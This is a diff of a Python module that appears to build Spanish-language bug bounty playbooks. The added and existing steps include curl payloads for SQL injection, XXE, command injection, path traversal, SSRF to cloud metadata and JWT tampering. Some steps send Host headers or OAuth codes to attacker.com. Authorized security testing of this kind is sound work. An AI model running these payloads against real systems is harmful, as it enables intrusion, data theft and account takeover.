@@ -25,6 +25,8 @@ CATEGORY_KEYWORDS = [
     ("ssti", ("ssti", "template injection", "plantilla")),
     ("lfi", ("lfi", "path traversal", "directory traversal", "file inclusion", "traversal")),
     ("xxe", ("xxe", "xml external", "entidad externa")),
+    ("jwt", ("jwt", "json web token", "bearer", "alg=none", "firma jwt", "claims de rol")),
+    ("auth_reset", ("reset de contraseña", "reset password", "olvidé mi contraseña", "forgot password", "host header injection", "x-forwarded-host")),
     ("auth", ("jwt", "token", "session", "sesión", "sesion", "2fa", "mfa", "login", "authentication", "autenticación", "autenticacion", "reset", "oauth")),
     ("csrf", ("csrf", "cross site request forgery", "cross-site request forgery")),
     ("upload", ("file upload", "subida de archivo", "unrestricted upload", "arbitrary file")),
@@ -33,6 +35,8 @@ CATEGORY_KEYWORDS = [
     ("race", ("race condition", "condición de carrera", "condicion de carrera")),
     ("takeover", ("subdomain takeover", "takeover", "cname colgante", "dangling")),
     ("secrets", ("secret", "secreto", "api key", "api_key", "credential", "credencial", "hardcoded", "token filtrado")),
+    ("business_logic", ("business logic", "flujo de negocio", "bypass de workflow", "workflow", "paso final", "estado del flujo")),
+    ("insecure_deserialization", ("deserialización", "deserializacion", "pickle", "ysoserial", "phpggc", "object serialization", "objeto serializado")),
 ]
 
 
@@ -70,8 +74,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "3) Anota el patrón del identificador (numérico secuencial, UUID, hash) y el valor "
                 "exacto de TU objeto (Cuenta A)."
             ),
-            "command": "curl -sk '{asset}' -H 'Authorization: Bearer <TOKEN_DE_A>'",
+            "command": "curl -s -i '{asset}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'User-Agent: <tu-usuario>-BugBountyAI' | head -n 40",
             "screenshot": "Captura de Proxy > HTTP history con tu petición seleccionada y, en el panel inferior, la URL con tu ID de objeto (Cuenta A) y la respuesta 200 con tus datos.",
+            "expected": "Ves tu propia petición en HTTP history y la respuesta 200 contiene datos tuyos (nombre, email, id de la Cuenta A). Anota el ID exacto que aparece en la URL.",
         },
         {
             "title": "Obtener el ID del objeto de la Cuenta B (víctima)",
@@ -83,6 +88,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura del perfil de la Cuenta B mostrando su objeto y el ID (p. ej. 1002), para probar luego que A accede a algo que es de B.",
+            "expected": "Tienes dos IDs distintos: el de tu objeto en la Cuenta A y el del objeto equivalente en la Cuenta B.",
         },
         {
             "title": "Reemplazar el ID en Repeater con la sesión de A",
@@ -94,8 +100,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "5) Si devuelve 200 con los datos de la Cuenta B, es un IDOR confirmado: estás "
                 "leyendo datos de otra cuenta usando TU sesión."
             ),
-            "command": "curl -sk '{asset_b}' -H 'Authorization: Bearer <TOKEN_DE_A>'",
+            "command": "curl -s -i '{asset_b}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'User-Agent: <tu-usuario>-BugBountyAI' | head -n 40",
             "screenshot": "Captura de Repeater con la petición enviada por la Cuenta A pidiendo el ID de la Cuenta B, mostrando Status 200 y en la respuesta datos que pertenecen a B (tu marca de prueba). Resalta el ID y el dato que confirma el acceso cruzado.",
+            "expected": "Con la sesión de A, la respuesta es 200 y el cuerpo contiene datos de la Cuenta B (nombre/email/ID que no son tuyos). Eso confirma el IDOR. Si devuelve 403/404 o datos de A, no es IDOR (o hay otro control).",
         },
         {
             "title": "Comprobar escritura y IDs vecinos (ampliar impacto)",
@@ -109,8 +116,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "3) NO extraigas datos masivos de usuarios reales: con 1–2 IDs propios basta para "
                 "demostrarlo; parar ahí es parte del alcance responsable."
             ),
-            "command": "curl -sk -X PUT '{asset_b}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'Content-Type: application/json' -d '{\"note\":\"poc-idor\"}'",
+            "command": "curl -s -i -X PUT '{asset_b}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'Content-Type: application/json' -H 'User-Agent: <tu-usuario>-BugBountyAI' -d '{\"note\":\"poc-idor\"}' | head -n 40",
             "screenshot": "Captura de Repeater (o del resultado de Intruder) mostrando que A puede modificar o enumerar objetos de B. Incluye el verbo HTTP y el Status.",
+            "expected": "PUT/DELETE sobre el objeto de B devuelve 200/204 y acepta el cambio, o Intruder lista varios IDs ajenos con 200. Eso eleva el impacto (escritura, no solo lectura).",
         },
     ],
     "ssrf": [
@@ -125,6 +133,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "interactsh-client",
             "screenshot": "Captura de Burp Collaborator (o de interactsh-client en la terminal) con el subdominio único que vas a usar como canario.",
+            "expected": "Tienes un subdominio único solo tuyo (p. ej. a1b2c3d4.oastify.com) listo para inyectar.",
         },
         {
             "title": "Inyectar tu canario en el parámetro que acepta una URL",
@@ -136,8 +145,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "5) Revisa Collaborator > «Poll now» (o la consola de interactsh): si aparece una "
                 "interacción DNS/HTTP desde la IP del objetivo, el servidor hizo la petición por ti."
             ),
-            "command": "curl -sk -X POST '{asset}' -H 'Content-Type: application/json' -d '{\"url\":\"http://<TU-ID>.oastify.com\"}'",
+            "command": "curl -s -i -X POST '{asset}' -H 'Content-Type: application/json' -H 'User-Agent: <tu-usuario>-BugBountyAI' -d '{\"url\":\"http://<TU-ID>.oastify.com\"}' | head -n 40",
             "screenshot": "Captura de Burp Collaborator con la interacción DNS/HTTP recibida (fecha, tipo e IP de origen) junto a la petición que la provocó en Repeater.",
+            "expected": "En Collaborator / interactsh aparece una interacción (DNS o HTTP) cuya IP de origen es del objetivo. Eso confirma SSRF: el servidor del programa llamó a tu dominio.",
         },
         {
             "title": "Intentar escalar a metadata de la nube / servicios internos",
@@ -149,8 +159,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "3) Si la respuesta refleja contenido interno (o cambia Status/Length frente a un "
                 "dominio externo), documenta la diferencia SIN volcar credenciales completas."
             ),
-            "command": "curl -sk -X POST '{asset}' -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254/latest/meta-data/\"}'",
+            "command": "curl -s -i -X POST '{asset}' -H 'Content-Type: application/json' -H 'User-Agent: <tu-usuario>-BugBountyAI' -d '{\"url\":\"http://169.254.169.254/latest/meta-data/\"}' | head -n 40",
             "screenshot": "Captura de Repeater mostrando la respuesta del objetivo al apuntar a un recurso interno (metadata/localhost), con la diferencia de Status/Length respecto a un dominio externo. Oculta cualquier credencial.",
+            "expected": "La respuesta contiene metadatos internos (id de instancia, IPs privadas, roles) o un Status/Length distinto al de un dominio externo. Si ves credenciales, detente: solo anota que son accesibles, no las extraigas.",
         },
     ],
     "xss": [
@@ -163,8 +174,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "pestaña Response > Ctrl+F > bbaixss123) y fíjate en el CONTEXTO donde aparece: "
                 "¿dentro de HTML, de un atributo, de <script>, de un href?"
             ),
-            "command": "curl -sk '{asset}' | grep -n 'bbaixss123'",
+            "command": "curl -s '{asset}' | grep -n 'bbaixss123'",
             "screenshot": "Captura de la respuesta en Burp con tu marca única reflejada, resaltando el contexto (HTML/atributo/script) donde aparece.",
+            "expected": "Tu marca única (bbaixss123) aparece en la respuesta del servidor. Anota el contexto: ¿está dentro de una etiqueta HTML, de un atributo o dentro de <script>?",
         },
         {
             "title": "Construir el payload según el contexto y enviarlo por Repeater",
@@ -175,8 +187,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "4) Coloca el payload en el parámetro, pulsa Send y comprueba en Response que sale "
                 "sin escapar (sin convertir < en &lt;)."
             ),
-            "command": "curl -sk -G '{asset}' --data-urlencode 'q=<img src=x onerror=alert(document.domain)>'",
+            "command": "curl -s -G '{asset}' --data-urlencode 'q=<img src=x onerror=alert(document.domain)>' -H 'User-Agent: <tu-usuario>-BugBountyAI' -i | head -n 40",
             "screenshot": "Captura de Repeater con el payload en la petición y, en la respuesta, el payload devuelto SIN escapar (los < siguen siendo <).",
+            "expected": "El payload que enviaste aparece en la respuesta SIN escapar (los < y > siguen tal cual). Si se escapan (&lt; &gt;), no hay XSS en ese contexto.",
         },
         {
             "title": "Probar la ejecución real en el navegador",
@@ -191,6 +204,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura del navegador con el alert(document.domain) visible y la barra de direcciones mostrando el dominio del objetivo y la URL con el payload.",
+            "expected": "Aparece un cuadro de alert con el dominio del objetivo (p. ej. «ejemplo.com»). Eso confirma ejecución de JavaScript en el origen vulnerable = XSS.",
         },
     ],
     "sqli": [
@@ -204,8 +218,9 @@ PLAYBOOKS: dict[str, list[dict]] = {
                 "5) Para inyección ciega por tiempo, prueba una carga que duerma el servidor y "
                 "compara el tiempo de respuesta (columna Time en Repeater)."
             ),
-            "command": "curl -sk -G '{asset}' --data-urlencode \"id=1' AND SLEEP(5)-- -\" -w '\\nTiempo: %{time_total}s\\n'",
+            "command": "curl -s -G '{asset}' --data-urlencode \"id=1' AND SLEEP(5)-- -\" -H 'User-Agent: <tu-usuario>-BugBountyAI' -w '\\nTiempo: %{time_total}s\\n' | head -n 40",
             "screenshot": "Captura de Repeater mostrando la diferencia entre 1=1 y 1=2 (o el retardo de la inyección por tiempo), con Status/Length/Time visibles.",
+            "expected": "Las respuestas de AND 1=1 y AND 1=2 difieren (distinto Status/Length/cuerpo), o la inyección por tiempo retarda ~5 segundos. Eso confirma SQLi sin volcar datos reales.",
         },
         {
             "title": "Confirmar de forma controlada con sqlmap",
@@ -219,6 +234,19 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "sqlmap -r request.txt -p id --batch --banner --current-user --current-db --level 1 --risk 1",
             "screenshot": "Captura de la terminal con sqlmap confirmando el parámetro inyectable y el DBMS/usuario/BD actual (sin datos de clientes reales).",
+            "expected": "sqlmap confirma que el parámetro es inyectable y muestra el DBMS (MySQL, PostgreSQL…), el usuario de la BD y la BD actual. Eso es suficiente como prueba de impacto.",
+        },
+        {
+            "title": "Extraer información de forma controlada (versión, usuario, BD)",
+            "detail": (
+                "1) Usa sqlmap con opciones de bajo nivel para extraer solo metadatos no sensibles del servidor.\n"
+                "2) Comandos seguros: --current-user, --current-db, --banner, --hostname. NO uses --dump, --tables, --passwords ni nada que exponga datos de usuarios reales.\n"
+                "3) Guarda la salida como evidencia del impacto: qué DBMS corre, bajo qué usuario y qué BD actual.\n"
+                "4) Detente aquí: demostrar la inyección y el DBMS es suficiente para el reporte."
+            ),
+            "command": "sqlmap -r request.txt -p id --batch --banner --current-user --current-db --hostname --level 1 --risk 1",
+            "screenshot": "Captura de la terminal con sqlmap mostrando el DBMS, el usuario de la BD, la BD actual y el hostname (sin datos de tablas de usuarios reales).",
+            "expected": "sqlmap muestra el banner del DBMS, el usuario de conexión, la BD actual y el hostname del servidor. Eso confirma el entorno vulnerable sin exponer datos de terceros.",
         },
     ],
     "open_redirect": [
@@ -232,6 +260,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -i '{asset}' | grep -i '^location:'",
             "screenshot": "Captura de Repeater con el parámetro apuntando a tu dominio y la cabecera Location de la respuesta redirigiendo fuera del sitio.",
+            "expected": "La respuesta devuelve un 30x con la cabecera Location: https://example.net (tu dominio), o el navegador te lleva fuera del sitio. Eso confirma open redirect.",
         },
         {
             "title": "Probar bypasses y valorar el encadenado",
@@ -244,6 +273,21 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura del navegador siguiendo la redirección hasta tu dominio externo, con la URL de origen (del objetivo) y el destino visibles.",
+            "expected": "El navegador te redirige fuera del sitio objetivo a tu dominio controlado. Eso confirma que el open redirect es explotable.",
+        },
+        {
+            "title": "Encadenar con OAuth (robo de código de autorización)",
+            "detail": (
+                "1) Localiza el flujo de OAuth/OpenID Connect del programa (login con Google, GitHub, etc.).\n"
+                "2) Busca el parámetro redirect_uri en la petición de autorización.\n"
+                "3) Cambia su valor por tu open redirect (p. ej. https://tu-dominio.com/redirect?next=https://attacker.com/steal?code=CODE).\n"
+                "4) Completa el flujo de login: el servidor redirige a tu open redirect con el código de autorización en la URL.\n"
+                "5) Captura el código desde tu servidor y úsalo para intercambiarlo por un token de acceso (account takeover).\n"
+                "6) Solo con tus propias cuentas de prueba; nunca captures códigos de usuarios reales."
+            ),
+            "command": "",
+            "screenshot": "Captura de tu servidor/registros mostrando el código de autorización (code) recibido tras el flujo OAuth encadenado con el open redirect. Tapa cualquier dato de usuario real.",
+            "expected": "Recibes en tu servidor el parámetro `code` de OAuth tras la redirección encadenada. Eso demuestra account takeover vía OAuth + open redirect (severidad alta/crítica).",
         },
     ],
     "ssti": [
@@ -256,6 +300,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -G '{asset}' --data-urlencode 'name={{7*7}}'",
             "screenshot": "Captura de Repeater con {{7*7}} en la petición y 49 en la respuesta, probando la evaluación en servidor.",
+            "expected": "La respuesta muestra 49 (u otro resultado de la operación matemática), lo que significa que el servidor evaluó tu plantilla: hay SSTI.",
         },
         {
             "title": "Demostrar impacto de forma mínima",
@@ -283,6 +328,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -G '{asset}' --data-urlencode 'file=../../../../etc/passwd'",
             "screenshot": "Captura de Repeater con la secuencia de traversal en la petición y el contenido de /etc/passwd (o win.ini) en la respuesta.",
+            "expected": "La respuesta muestra el contenido de /etc/passwd (p. ej. «root:x:0:0») o de win.ini. Eso confirma que se lee un fichero arbitrario del servidor = LFI / path traversal.",
         },
     ],
     "xxe": [
@@ -297,6 +343,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -X POST '{asset}' -H 'Content-Type: application/xml' --data '<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/hostname\">]><r>&x;</r>'",
             "screenshot": "Captura de Repeater con el payload XXE en la petición y, en la respuesta, el contenido del fichero local (o la interacción OOB en Collaborator para el caso ciego).",
+            "expected": "La respuesta muestra el contenido del fichero local (p. ej. el hostname del servidor) o recibes la interacción OOB en Collaborator. Eso confirma XXE.",
         },
     ],
     "auth": [
@@ -310,6 +357,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "jwt_tool <TOKEN>",
             "screenshot": "Captura del JWT decodificado mostrando alg, exp y los claims (rol, id de usuario). Tapa el token completo.",
+            "expected": "Ves el header y payload del JWT descodificados: el algoritmo (alg), la expiración (exp) y los claims de rol/usuario. Eso te dice qué vectores probar a continuación.",
         },
         {
             "title": "Probar la manipulación (alg=none, firma, caducidad, rol)",
@@ -322,6 +370,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "jwt_tool <TOKEN> -X a -I -pc role -pv admin",
             "screenshot": "Captura de Repeater enviando el token manipulado a un endpoint protegido y recibiendo 200 con privilegios o datos que no deberías tener.",
+            "expected": "El servidor acepta el token manipulado (200) y te devuelve datos o privilegios de administrador, o un token caducado sigue funcionando. Eso confirma el fallo de autenticación/autorización.",
         },
         {
             "title": "Verificar el fallo con dos cuentas / sesión limpia",
@@ -334,6 +383,44 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura que demuestra el acceso no autorizado reproducido desde una sesión limpia (perfil distinto), con la marca de tus cuentas de prueba.",
+        },
+    ],
+    "auth_reset": [
+        {
+            "title": "Localizar el endpoint de reset de contraseña",
+            "detail": (
+                "1) Encuentra la función «¿Olvidaste tu contraseña?» / «Reset de contraseña» en la app.\n"
+                "2) Con Burp interceptando, solicita un reset con tu propia cuenta de prueba (Cuenta A).\n"
+                "3) En Proxy > HTTP history localiza la petición POST al endpoint de reset (p. ej. /api/auth/reset-password).\n"
+                "4) Anota el cuerpo de la petición y las cabeceras (Content-Type, host, etc.)."
+            ),
+            "command": "curl -s -i -X POST '{asset}' -H 'Content-Type: application/json' -H 'User-Agent: <tu-usuario>-BugBountyAI' -d '{\"email\":\"cuentaA@test.com\"}' | head -n 40",
+            "screenshot": "Captura de HTTP history con la petición de reset de contraseña y su respuesta (200/202/302).",
+            "expected": "Localizas el endpoint de reset y su formato de petición. La respuesta confirma que el servidor aceptó la solicitud de reset para tu email.",
+        },
+        {
+            "title": "Probar Host header injection en el reset",
+            "detail": (
+                "1) Envía la petición de reset a Repeater.\n"
+                "2) Añade o modifica la cabecera Host (o X-Forwarded-Host) apuntando a tu dominio controlado (p. ej. attacker.com).\n"
+                "3) Reenvía la petición y observa si el enlace de reset en la respuesta (o en el email que recibes) apunta a tu dominio.\n"
+                "4) Si el servidor genera el enlace de reset usando tu Host, un atacante podría robar el token de reset al hacer clic la víctima.\n"
+                "5) Solo con tu propia cuenta de prueba; nunca captures tokens de usuarios reales."
+            ),
+            "command": "curl -s -i -X POST '{asset}' -H 'Content-Type: application/json' -H 'Host: attacker.com' -H 'X-Forwarded-Host: attacker.com' -H 'User-Agent: <tu-usuario>-BugBountyAI' -d '{\"email\":\"cuentaA@test.com\"}' | head -n 40",
+            "screenshot": "Captura de Repeater con la cabecera Host: attacker.com y la respuesta donde el enlace de reset (o Location) apunta a attacker.com.",
+            "expected": "La respuesta incluye un enlace de reset que apunta a tu dominio controlado (attacker.com) en lugar del dominio original. Eso confirma Host header injection en el reset de contraseña (account takeover).",
+        },
+        {
+            "title": "Documentar la cadena completa (solo con cuentas propias)",
+            "detail": (
+                "1) Si confirmas el inyección, documenta la cadena completa: petición de reset con Host manipulado → enlace de reset recibido → uso del token (solo con tu cuenta B de prueba).\n"
+                "2) No completes el reset de una cuenta real; solo demuestra que el token llegaría a tu servidor.\n"
+                "3) Captura el email o la respuesta con el token de reset (tapa datos de terceros)."
+            ),
+            "command": "",
+            "screenshot": "Captura del email o respuesta mostrando el enlace de reset con tu dominio (tapa el token real y datos de terceros).",
+            "expected": "Tienes documentada la cadena completa: el servidor genera un enlace de reset hacia tu dominio con un token válido para tu cuenta de prueba. Eso confirma el impacto de account takeover.",
         },
     ],
     "csrf": [
@@ -349,6 +436,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -X POST '{asset}' -H 'Cookie: session=<COOKIE_DE_A>' -d 'email=atacante@test.com'",
             "screenshot": "Captura de Repeater con la petición sin token CSRF (o inválido) devolviendo 200 y aplicando el cambio con solo la cookie de sesión.",
+            "expected": "Sin el token anti-CSRF (o con uno inválido), la petición devuelve 200 y se aplica el cambio (email cambiado, borrado, transferencia…). Eso confirma que no hay protección CSRF efectiva.",
         },
         {
             "title": "Generar y probar el PoC HTML",
@@ -361,6 +449,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura del PoC HTML ejecutándose en el navegador de la Cuenta B y el resultado (el cambio aplicado en la cuenta de B).",
+            "expected": "Al abrir el PoC con la sesión de la Cuenta B, la acción se ejecuta sola (cambio de email, borrado…) sin que B lo consienta. Eso es la prueba de CSRF.",
         },
     ],
     "upload": [
@@ -388,6 +477,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -X POST '{asset}' -F 'file=@poc.php.jpg;type=image/jpeg'",
             "screenshot": "Captura de Repeater con el fichero manipulado aceptado y del navegador/terminal accediendo a la URL donde el PoC inocuo se ejecuta o renderiza.",
+            "expected": "El servidor acepta el fichero con extensión/script no permitido y, al acceder a su URL, se ejecuta o renderiza tu contenido inocuo (p. ej. muestra 123 o salta un alert). Eso confirma subida insegura.",
         },
     ],
     "rce": [
@@ -401,6 +491,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -G '{asset}' --data-urlencode 'host=127.0.0.1; id'",
             "screenshot": "Captura de Repeater con la salida de `id` (uid=/gid=) en la respuesta, o la interacción recibida en Collaborator para el caso ciego.",
+            "expected": "La respuesta incluye la salida de `id` (uid=…/gid=…) o recibes la interacción OOB en Collaborator. Eso confirma que ejecutaste comandos en el servidor = RCE / inyección de comandos.",
         },
         {
             "title": "Demostrar el alcance sin dañar el sistema",
@@ -426,6 +517,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -i '{asset}' -H 'Origin: https://evil.example' | grep -i '^access-control'",
             "screenshot": "Captura de Repeater con Origin: https://evil.example en la petición y, en la respuesta, Access-Control-Allow-Origin reflejándolo junto a Allow-Credentials: true.",
+            "expected": "La respuesta devuelve Access-Control-Allow-Origin: https://evil.example (reflejo de tu origen arbitrario) y Access-Control-Allow-Credentials: true. Eso confirma CORS mal configurado: cualquier web puede leer datos autenticados.",
         },
         {
             "title": "PoC de robo de datos desde un origen externo",
@@ -463,6 +555,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "seq 1 20 | xargs -P 20 -I_ curl -sk -o /dev/null -w '%{http_code}\\n' -X POST '{asset}' -H 'Authorization: Bearer <TOKEN>' -d 'code=CUPONUNICO'",
             "screenshot": "Captura mostrando el conteo final (p. ej. el saldo/cupón aplicado N veces) que demuestra que la acción de un solo uso se ejecutó varias veces.",
+            "expected": "La acción de un solo uso se aplicó más veces de las permitidas (p. ej. el cupón se canjeó varias veces con una sola solicitud lógica). Eso confirma race condition con impacto económico.",
         },
     ],
     "takeover": [
@@ -476,6 +569,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "dig CNAME {host} +short && curl -sk -i https://{host}",
             "screenshot": "Captura con la salida de dig mostrando el CNAME al proveedor externo y la respuesta del subdominio con el mensaje de recurso inexistente.",
+            "expected": "dig muestra un CNAME a un servicio externo (GitHub Pages, Heroku, S3…) y al visitar el subdominio aparece un error de «recurso no existe» de ese proveedor. Eso indica que el CNAME está colgante y el servicio es reclamable.",
         },
         {
             "title": "Reclamar el recurso con una prueba inofensiva",
@@ -489,6 +583,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura del subdominio del objetivo sirviendo tu página de PoC identificada, con la URL del objetivo en la barra de direcciones.",
+            "expected": "Tras reclamar el recurso, al visitar el subdominio del objetivo se ve TU página de PoC (identificada). Eso confirma el subdomain takeover. Libera el recurso tras documentarlo.",
         },
     ],
     "secrets": [
@@ -503,6 +598,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk '{asset}' | grep -niE '(api[_-]?key|secret|token|authorization|AKIA[0-9A-Z]{16})'",
             "screenshot": "Captura del fichero/respuesta con el secreto localizado y su contexto (nombre de variable/servicio). Tapa parcialmente el valor del secreto.",
+            "expected": "Localizas un patrón de secreto (api_key, secret, token…) y su contexto: a qué servicio pertenece y qué variable es. Tapa el valor real antes de capturar.",
         },
         {
             "title": "Validar que el secreto es real con la llamada mínima",
@@ -516,6 +612,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "",
             "screenshot": "Captura de la respuesta que confirma que el secreto es válido (p. ej. un endpoint de identidad devolviendo 200), sin volcar datos sensibles.",
+            "expected": "Con una sola petición de bajo impacto (p. ej. «quién soy» de la API) confirmas que el secreto es válido y qué permisos otorga. No exfiltres datos de terceros.",
         },
     ],
     "bfla": [
@@ -529,6 +626,7 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk '{asset}' -H 'Authorization: Bearer <TOKEN-USUARIO-NORMAL>'",
             "screenshot": "Captura del origen del endpoint privilegiado (JS/doc/respuesta) que un usuario normal no debería poder invocar.",
+            "expected": "Identificas una ruta de administración u otra función privilegiada (en el JS, la documentación o /api/admin/*) que un usuario normal no debería invocar.",
         },
         {
             "title": "Invocar la función privilegiada con un usuario normal",
@@ -540,6 +638,81 @@ PLAYBOOKS: dict[str, list[dict]] = {
             ),
             "command": "curl -sk -X POST '{asset}' -H 'Authorization: Bearer <TOKEN-USUARIO-NORMAL>' -H 'Content-Type: application/json' -d '{}'",
             "screenshot": "Captura de Repeater con el endpoint de administración ejecutado usando el token de un usuario normal (Status 200 y la acción aplicada).",
+            "expected": "Con el token de un usuario normal, el endpoint privilegiado responde 200 y ejecuta la acción de administración. Eso confirma BFLA: la autorización solo está en la UI, no en el servidor.",
+        },
+    ],
+    "business_logic": [
+        {
+            "title": "Mapear el flujo de varios pasos y localizar el salto",
+            "detail": (
+                "1) Con Burp interceptando, navega el flujo completo con la Cuenta A (p. ej. registro → verificación → pago → confirmación).\n"
+                "2) En Proxy > HTTP history anota cada petición y su orden.\n"
+                "3) Identifica el paso final (el que aplica el cambio/entrega el recurso) y comprueba si se puede llamar directamente sin haber hecho los pasos previos.\n"
+                "4) Si el servidor acepta el paso final sin validar el estado previo, hay bypass de workflow."
+            ),
+            "command": "curl -s -i '{asset}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'Content-Type: application/json' -H 'User-Agent: <tu-usuario>-BugBountyAI' | head -n 40",
+            "screenshot": "Captura de HTTP history mostrando todas las peticiones del flujo y la petición al paso final ejecutada directamente.",
+            "expected": "El paso final del flujo devuelve 200 y aplica el cambio aunque no hayas ejecutado los pasos previos. Eso confirma que el estado no se valida en servidor.",
+        },
+        {
+            "title": "Confirmar el impacto con una sesión limpia",
+            "detail": (
+                "1) Repite el paso final desde un perfil limpio (sin cookies previas del flujo) para descartar estado residual.\n"
+                "2) Si sigue funcionando, documenta la petición mínima y el cambio aplicado.\n"
+                "3) Usa solo tus propias cuentas de prueba y cambios inocuos."
+            ),
+            "command": "curl -s -i '{asset}' -H 'Authorization: Bearer <TOKEN_DE_A>' -H 'Content-Type: application/json' -d '{\"step\":\"final\",\"action\":\"confirm\"}' | head -n 40",
+            "screenshot": "Captura de la petición al paso final desde sesión limpia devolviendo 200 y aplicando el cambio.",
+            "expected": "Desde una sesión limpia el paso final sigue funcionando. Eso confirma el bypass de workflow sin depender de pasos previos.",
+        },
+    ],
+    "insecure_deserialization": [
+        {
+            "title": "Identificar el punto de deserialización",
+            "detail": (
+                "1) Busca entradas que reciban objetos serializados: cookies en formato base64, parámetros con `rO0AB` (Java), `phar://` (PHP), pickle, o headers como `X-Data` con contenido codificado.\n"
+                "2) En Burp, intercepta una petición que envíe un objeto serializado y cópiala a Repeater.\n"
+                "3) Prueba modificaciones mínimas del objeto serializado para ver si el servidor lo procesa o lanza error de deserialización."
+            ),
+            "command": "curl -s -i '{asset}' -H 'Cookie: session=<COOKIE_SERIALIZADO_DE_A>' -H 'User-Agent: <tu-usuario>-BugBountyAI' | head -n 40",
+            "screenshot": "Captura de Repeater con el objeto serializado en la cookie/parámetro y la respuesta del servidor.",
+            "expected": "Localizas un objeto serializado (base64, Java, PHP, pickle…) que el servidor deserializa. Anota su formato y dónde se envía.",
+        },
+        {
+            "title": "Probar payload de PoC inofensivo (solo si el programa lo permite)",
+            "detail": (
+                "1) Genera un payload de deserialización inofensivo (p. ej. que ejecute `id` o `whoami`) con la herramienta correspondiente (ysoserial para Java, phpggc para PHP).\n"
+                "2) Sustituye el objeto serializado en la petición y envía.\n"
+                "3) Si la respuesta incluye la salida del comando o cambia el comportamiento, hay deserialización insegura. No entregues reverse shells persistentes."
+            ),
+            "command": "",
+            "screenshot": "Captura de Repeater con el payload de deserialización y la respuesta del servidor (salida inofensiva o cambio de comportamiento).",
+            "expected": "El servidor procesa el objeto manipulado y ejecuta el payload de PoC (muestra salida de `id`, `whoami`, o cambia el comportamiento). Eso confirma deserialización insegura.",
+        },
+    ],
+    "jwt": [
+        {
+            "title": "Decodificar el JWT y analizar claims",
+            "detail": (
+                "1) Captura el JWT en la cabecera Authorization (`Bearer <TOKEN>`) o en una cookie desde HTTP history.\n"
+                "2) Pégalo en Burp Decoder o jwt.io y decodifica header y payload.\n"
+                "3) Fíjate en `alg` (algoritmo), `exp` (expiración), y claims de rol/usuario (`role`, `is_admin`, `sub`).\n"
+                "4) Si `alg` es `none`, o el token no tiene firma comprobada, anótalo como candidato a manipulación."
+            ),
+            "command": "jwt_tool <TOKEN> -I",
+            "screenshot": "Captura del JWT decodificado mostrando alg, exp y claims. Tapa el valor completo del token.",
+            "expected": "Ves el header y payload del JWT: algoritmo, expiración y claims. Identificas vectores de ataque (alg=none, firma débil, claims modificables).",
+        },
+        {
+            "title": "Manipular el JWT y reenviarlo",
+            "detail": _repeater(
+                "3) Prueba vectores: cambiar `alg` a `none` y vaciar la firma; cambiar un claim de rol (user → admin); reutilizar un token tras logout.\n"
+                "4) Envía el token manipulado a un endpoint protegido y compara Status/contenido.\n"
+                "5) Si una variante manipulada sigue autenticada o escala privilegios, es reportable."
+            ),
+            "command": "jwt_tool <TOKEN> -X a -I -pc role -pv admin",
+            "screenshot": "Captura de Repeater enviando el token manipulado a un endpoint protegido y recibiendo 200 con privilegios o datos ajenos.",
+            "expected": "El servidor acepta el token manipulado (200) y te devuelve datos o privilegios de administrador, o acepta un token caducado. Eso confirma fallo de autenticación/autorización vía JWT.",
         },
     ],
 }
@@ -574,8 +747,33 @@ def instantiate(category: str, finding: dict) -> list[dict]:
             "detail": fill(st.get("detail", "")),
             "command": fill(st.get("command", "")),
             "screenshot": fill(st.get("screenshot", "")),
+            "expected": fill(st.get("expected", "")),
         })
     return out
+
+
+def placeholders_glossary() -> str:
+    """Glosario de los placeholders que aparecen en los comandos, escrito para un no experto."""
+    return (
+        "GLOSARIO DE VALORES A RELLENAR (sustituye todo lo que va entre <> por tus datos reales):\n"
+        "- {asset}: la URL completa del objetivo que está dentro del scope (p. ej. "
+        "https://app.objetivo.com/api/usuarios/42). Nunca uses un dominio ajeno al programa.\n"
+        "- {asset_b}: la misma URL pero con el ID cambiado al de la Cuenta B (víctima).\n"
